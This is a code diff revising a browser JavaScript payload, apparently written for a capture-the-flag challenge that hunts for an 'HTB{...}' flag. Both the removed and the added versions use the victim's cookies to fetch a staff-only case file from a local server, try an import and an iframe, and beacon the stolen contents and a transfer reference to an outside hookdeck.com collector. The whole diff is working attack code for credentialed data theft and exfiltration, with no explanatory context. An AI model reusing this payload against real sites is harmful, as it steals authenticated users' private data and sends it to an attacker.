@@ -3,13 +3,14 @@
 const C="https://inspect.hookdeck.com/e/yd3cznnizrub1e";
 const TARGET="https://127.0.0.1:8443/staff/cases/BT-017/graph.mjs";
 const CASE="https://127.0.0.1:8443/staff/cases/BT-017";
-const send=(t,d)=>{const q=`?t=${encodeURIComponent(t)}&d=${encodeURIComponent(String(d).slice(0,3500))}&_=${Math.random()}`;try{new Image().src=C+q;}catch{}try{fetch(C+q,{mode:"no-cors",keepalive:true}).catch(()=>{});}catch{}};
-const report=(v,o)=>{try{const r=o?.transfers?.find(t=>t.id==="T-8814")?.reference??o?.transfers?.map(t=>t.reference).join(" | ");send(`FLAG_${v}`,r||JSON.stringify(o));}catch{send(`read_${v}`,JSON.stringify(o));}};
-send("start",location.href);
-addEventListener("error",e=>send("window_error",e.message),true);
-(async()=>{try{const m=await import(TARGET);report("import",m.caseGraph);}catch(e){send("import_err",e.message);}})();
-(async()=>{try{const r=await fetch(TARGET,{credentials:"include"});const b=await r.text();send("fetch_ok",`${r.status}::${b}`);try{report("fetch",JSON.parse(b.replace(/^export const caseGraph =\s*/,"").replace(/;\s*$/,"")));}catch{}}catch(e){send("fetch_err",e.message);}})();
-(async()=>{try{const r=await fetch(TARGET,{credentials:"include",mode:"no-cors"});send("nocors",`type=${r.type} status=${r.status}`);}catch(e){send("nocors_err",e.message);}})();
-(()=>{const f=document.createElement("iframe");f.src=CASE;f.onload=()=>send("frame","framed ok");f.onerror=()=>send("frame_err","iframe failed");document.body.appendChild(f);})();
-<script>(async()=>{try{const r=await fetch("https://127.0.0.1:8443/staff/cases/BT-017/graph.mjs",{credentials:"include",mode:"no-cors",redirect:"manual"});send("authcheck",`type=${r.type} status=${r.status}`);}catch(e){send("authcheck_err",e.message);}})();</script>
+const R={t:"result"};
+const beam=o=>{const q="?r="+encodeURIComponent(JSON.stringify(o)).slice(0,3500);try{new Image().src=C+q;}catch{}try{fetch(C+q,{mode:"no-cors",keepalive:true}).catch(()=>{});}catch{}};
+try{const f=document.createElement("iframe");f.src=CASE;f.onload=()=>R.frame="ok";f.onerror=()=>R.frame="err";document.body.appendChild(f);}catch(e){R.frame="x:"+e.message;}
+(async()=>{
+  try{const r=await fetch(TARGET,{credentials:"include",mode:"no-cors",redirect:"manual"});R.auth=r.type;}catch(e){R.auth="err:"+e.message;}
+  try{const r=await fetch(TARGET,{credentials:"include"});const b=await r.text();R.status=r.status;const m=b.match(/HTB\{[^}]*\}/);R.flag=m?m[0]:null;if(!m)R.body=b.slice(0,120);}catch(e){R.read="err:"+e.message;}
+  try{const m=await import(TARGET);R.import=m.caseGraph?.transfers?.find(t=>t.id==="T-8814")?.reference||"loaded";}catch(e){R.import="err:"+e.message;}
+  beam(R);
+})();
+setTimeout(()=>beam(R),9000);
 </script>
